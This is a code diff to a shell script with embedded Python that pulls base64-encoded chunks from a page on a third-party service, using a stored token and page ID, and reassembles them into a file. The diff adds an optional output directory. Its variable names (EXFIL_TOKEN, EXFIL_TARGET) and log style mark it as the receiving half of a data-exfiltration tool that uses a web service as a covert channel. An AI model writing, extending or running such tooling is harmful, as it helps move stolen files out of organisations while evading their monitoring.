@@ -6,8 +6,8 @@ if [ -f "$SCRIPT_DIR/.env" ]; then
     source "$SCRIPT_DIR/.env"
 fi
 
-if [ $# -ne 1 ]; then
-    echo "Usage: $0 <filename>"
+if [ $# -lt 1 ] || [ $# -gt 2 ]; then
+    echo "Usage: $0 <filename> [destination_path]"
     exit 1
 fi
 
@@ -17,14 +17,17 @@ if [ -z "$TOKEN" ] || [ -z "$PAGE_ID" ]; then
 fi
 
 TARGET="$1"
+DEST="${2:-.}"
 echo "[*] Searching for: $TARGET"
+echo "[*] Output dir  : $DEST"
 
-EXFIL_TOKEN="$TOKEN" EXFIL_PAGE="$PAGE_ID" EXFIL_TARGET="$TARGET" python3 - << 'PYEOF'
+EXFIL_TOKEN="$TOKEN" EXFIL_PAGE="$PAGE_ID" EXFIL_TARGET="$TARGET" EXFIL_DEST="$DEST" python3 - << 'PYEOF'
 import json, os, sys, re, subprocess, base64
 
 token  = os.environ['EXFIL_TOKEN']
 page   = os.environ['EXFIL_PAGE']
 target = os.environ['EXFIL_TARGET']
+dest   = os.environ['EXFIL_DEST']
 
 chunks = {}
 cursor = None
@@ -63,8 +66,11 @@ if not chunks:
 encoded = ''.join(chunks[k] for k in sorted(chunks))
 decoded = base64.b64decode(encoded)
 
-with open(target, 'wb') as f:
+output_path = os.path.join(dest, target)
+os.makedirs(dest, exist_ok=True)
+
+with open(output_path, 'wb') as f:
     f.write(decoded)
 
-print(f"[+] Reconstructed: {target} ({len(decoded)} bytes)")
+print(f"[+] Reconstructed: {output_path} ({len(decoded)} bytes)")
 PYEOF
